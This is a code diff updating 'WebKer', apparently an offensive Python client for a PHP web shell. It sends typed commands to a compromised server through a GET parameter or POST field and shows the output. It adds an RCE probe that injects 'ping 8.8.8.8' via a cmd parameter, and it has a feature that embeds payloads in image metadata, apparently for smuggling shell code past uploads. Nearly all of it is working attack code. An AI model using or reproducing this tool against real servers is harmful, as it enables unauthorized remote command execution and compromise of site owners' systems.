@@ -1,17 +1,25 @@
-VERSION = "1.0.0"
+VERSION = "1.1.0"
 
 import requests
 import argparse
 import re
 import exiftool
 import os
+import sys
+import time
+import datetime
+from json import loads
+from packaging import version
 from bs4 import BeautifulSoup
 from urllib.parse import urlparse
 from rich.console import Console
 from rich.table import Table
 from rich import box
+from rich.panel import Panel
+from rich.text import Text
 
 class WebKer:
+
     def __init__(self, url = None, parameter=None, method=None, image_path=None, payload=None,  cookie=None):
         self.url = url
         self.parameter = parameter
@@ -40,9 +48,10 @@ class WebKer:
         self.red = "\033[31m"
         self.white = "\033[0m"
         self.green = "\033[32m"
-        self.light_blue = "\033[94m"
-
-    def execute_command(self):
+        self.light_blue = "\033[94m" 
+        self.time_str = datetime.datetime.now().strftime("%H:%M:%S")
+        
+    def main(self):
         try:
            
            # When the URL starts with "http://"
@@ -76,47 +85,125 @@ class WebKer:
             if self.cookie:
                 headers["Cookie"] = self.cookie
 
-            if self.method.upper() == "GET":
+            parsed = urlparse(target_url)
+
+            # Is file available?
+            check_response = requests.get(target_url, headers=headers, timeout=10)
+
+            if check_response.status_code == 404:
+                print(
+                    f"[{self.light_blue}{self.time_str}{self.white}]"
+                    f"[{self.red}ERROR{self.white}] File not found. Please check the URL."
+                    )
+                return
+            elif check_response.status_code == 200:
+                print(f'[{self.light_blue}{self.time_str}{self.white}][{self.green}INFO{self.white}] File found. Proceeding with command execution...')
+
+                if args.url and args.parameter is None and args.method is None:
+
+                    # Detect RCE by checking for common command keywords in the query string
+                    url_test = f"{target_url}?cmd=ping 8.8.8.8"
+                    check_response = requests.get(url_test, headers=headers, timeout=10)
+
+                    if "Reply from" in check_response.text or "bytes from" in check_response.text:
+                            print(
+                                f"[{self.light_blue}{self.time_str}{self.white}]"
+                                f"[{self.red}WARNING{self.white}] "
+                                "Potential RCE detected in the URL. "
+                                "Please ensure you have permission to execute commands on the target."
+                            )
+
+                if args.url and args.parameter and args.method.upper() == "GET":
+
+                    # Check if the URL already has query parameters
+                    if parsed.query:
+                        full_url = f"{target_url}&{self.parameter}="
+
+                    else:
+                        full_url = f"{target_url}?{self.parameter}="
+
+                elif args.url and args.method.upper() == "POST":
+                    full_url = target_url
 
                 try:
-
                     while True:
-                        command = input("[*] WebKer > ").strip().lower()
+                        command = input("\n[*] WebKer > ").strip().lower()
 
                         if command == "exit":
-                            print('\n[*] Exiting WebKer...')
+                            print(
+                                f"\n[{self.light_blue}{self.time_str}{self.white}]"
+                                f'[{self.green}INFO{self.white}] Exiting WebKer...'
+                            )
                             break
 
-                        parsed = urlparse(target_url)
-
-                        if parsed.query:
-                            full_url = f"{target_url}&{self.parameter}={command}"
-
+                        if args.method.upper() == "GET":
+                            response = requests.get(
+                                f"{full_url}{command}",
+                                headers=headers,
+                                timeout=10
+                            )
+                        elif args.method.upper() == "POST":
+                            data = {"webker": command}
+                            response = requests.post(
+                                full_url,
+                                data=data,
+                                headers=headers,
+                                timeout=10
+                            )
                         else:
-                            full_url = f"{target_url}?{self.parameter}={command}"
+                            print(
+                                f"[{self.light_blue}{self.time_str}{self.white}]"
+                                f"[{self.red}ERROR{self.white}] Unsupported HTTP method: {args.method}")
+                            break
 
-                        response = requests.get(
-                            full_url,
-                            headers=headers,
-                            timeout=10
-                        )
-                        
                         if response.status_code == 200:
                             soup = BeautifulSoup(response.text, 'html.parser')
                             text = soup.get_text(separator=" ", strip=True)
-                            print(f"\n{text}\n")
+                            remove_strings = [
+                                "WebKer - Web Kerang",
+                                "Listen for incoming connections and execute commands.",
+                                "Command Interface",
+                                "Execute",
+                                "Output"
+                            ]
+
+                            for string in remove_strings:
+                                text = text.replace(string, "")
+
+                            text = "\n".join(
+                                line.strip()
+                                for line in text.splitlines()
+                                if line.strip()
+                            )
+
+                            # Output the command result in a rich panel
+                            self.console.print(
+                                Panel(
+                                    Text(text, style="white"),
+                                    title="[white]Command Output[/white]",
+                                    border_style="white",
+                                    padding=(1, 2),
+                                    expand=True
+                                )
+                            )
                         else:
-                            print(f"Error: {response.status_code}")
-                    
+                            print(
+                                f"[{self.light_blue}{self.time_str}{self.white}]"
+                                f"[{self.red}ERROR{self.white}] Error: {response.status_code}"
+                            )
                 except KeyboardInterrupt:
-                    print("\n[!] Ctrl+C detected!")
-              
+                    print(
+                        f"[{self.light_blue}{self.time_str}{self.white}]"
+                        f"[{self.red}ERROR{self.white}] Ctrl+C detected!")
+                    sys.exit(0)
+
         except Exception as e:
             return f"Error: {e}"
         
     def steganografi(self):
         if not os.path.isfile(self.image_path):
             print(
+                f"[{self.light_blue}{self.time_str}{self.white}]"
                 f"[{self.red}ERROR{self.white}] "
                 f"Image file not found: {self.image_path}"
             )
@@ -132,12 +219,14 @@ class WebKer:
                 )
 
             print(
+                f"[{self.light_blue}{self.time_str}{self.white}]"
                 f"[{self.green}INFO{self.white}] "
                 "Image metadata updated successfully."
             )
 
         except Exception as e:
             print(
+                f'[{self.light_blue}{self.time_str}{self.white}]'
                 f"[{self.red}ERROR{self.white}] "
                 f"Failed to update metadata: {e}"
             )
@@ -150,7 +239,7 @@ class WebKer:
 
             if not metadata_list:
                 self.console.print(
-                    "[yellow][!] Metadata not found.[/yellow]"
+                    "[white][!] Metadata not found.[/white]"
                 )
                 return
 
@@ -159,13 +248,13 @@ class WebKer:
             table = Table(
                 title=f"Image Metadata: {os.path.basename(self.image_path)}",
                 box=box.ROUNDED,
-                border_style="bright_blue",
-                header_style="bold cyan",
+                border_style="white",
+                header_style="white",
                 show_lines=False
             )
 
-            table.add_column("TAG", style="bold white", no_wrap=True)
-            table.add_column("VALUE", style="green", overflow="fold")
+            table.add_column("TAG", style="white", no_wrap=True)
+            table.add_column("VALUE", style="white", overflow="fold")
 
             for tag, value in metadata.items():
                 table.add_row(str(tag), str(value))
@@ -173,12 +262,56 @@ class WebKer:
             self.console.print()
             self.console.print(table)
             self.console.print(
-                f"\n[bold green][+][/bold green] "
-                f"Total metadata: {len(metadata)}"
+                f"\n[white][+] Total metadata: {len(metadata)}[/white]"
             )
 
         except Exception as e:
             self.console.print(f"[bold red][ERROR][/bold red] {e}")
+
+    def update(self):
+        META_URL = 'https://raw.githubusercontent.com/galihap76/webker/main/metadata.json'
+        req_meta = requests.get(META_URL, timeout=5)
+
+        if req_meta.status_code == 200:
+            metadata = req_meta.text
+            json_data = loads(metadata)
+            webker_version = json_data['version']
+
+            if version.parse(webker_version) > version.parse(VERSION):
+                print(
+                    f'[{self.light_blue}{self.time_str}{self.white}]'
+                    f'[{self.green}INFO{self.white}] New update available : {webker_version}')
+                ask_update = input(
+                    f'[{self.light_blue}{self.time_str}{self.white}]'
+                    f'[{self.green}INFO{self.white}] Do you want to update?[y/n]: ')
+
+                if ask_update.lower() == 'y':
+                    files = {
+                        "webker.py": "https://raw.githubusercontent.com/galihap76/webker/main/webker.py",
+                        "webker.php": "https://raw.githubusercontent.com/galihap76/webker/main/webker.php",
+                    }
+
+                    for filename, url in files.items():
+                        response = requests.get(url)
+
+                        if response.status_code == 200:
+                            with open(filename, "wb") as f:
+                                f.write(response.content)
+                            print(
+                                f'[{self.light_blue}{self.time_str}{self.white}]'
+                                f'[{self.green}INFO{self.white}] {filename} updated successfully.')
+                        else:
+                            print(
+                                f'[{self.light_blue}{self.time_str}{self.white}]'
+                                f'[{self.red}ERROR{self.white}] Failed to update {filename}. Status code: {response.status_code}')
+                    
+                else:
+                    pass
+            else:
+                print(
+                    f'[{self.light_blue}{self.time_str}{self.white}]'
+                    f'[{self.green}INFO{self.white}] Already up to date!'
+                )
         
 def parse_arguments():
     parser = argparse.ArgumentParser(
@@ -218,6 +351,12 @@ def parse_arguments():
     )
 
     parser.add_argument(
+        "--update",
+        action="store_true",
+        help="Check for and install updates"
+    )
+
+    parser.add_argument(
         "--payload", "--payload",
         type=str,
         help="Insert payload to be embedded in the image metadata (requires --steganografi)"
@@ -230,18 +369,39 @@ def parse_arguments():
 if __name__ == "__main__":
     args = parse_arguments()
 
-    if args.url and args.parameter and args.method:
-        webker = WebKer(args.url, args.parameter, args.method, cookie=args.cookie)
-        webker.execute_command()
+    # Detect RCE
+    if args.url and args.parameter is None and args.method is None:
+        webker = WebKer(args.url, cookie=args.cookie)
+        webker.main()
 
+    # GET method
+    elif args.url and args.parameter and args.method == "GET":
+        webker = WebKer(args.url, args.parameter, args.method, cookie=args.cookie)
+        webker.main()
+    
+    # POST method
+    elif args.url and args.method == "POST":
+        webker = WebKer(args.url, args.method, cookie=args.cookie)
+        webker.main()
+
+    # Steganography
     elif args.steganografi and args.payload:
         if args.payload is None:
             print("--payload is required when using --steganografi")
         else:
             webker = WebKer(image_path=args.steganografi, payload=args.payload)
             webker.steganografi()
+
+    # Analyze metadata
     elif args.analyze:
         webker = WebKer(image_path=args.analyze)
         webker.analyze_metadata()
+
+    # Update
+    elif args.update:
+        webker = WebKer()
+        webker.update()
+
+    # Invalid usage
     else:
         print("Please provide the required arguments: --url, --parameter, and --method for command execution, or --steganografi with --payload for metadata modification, or --analyze for metadata analysis.")
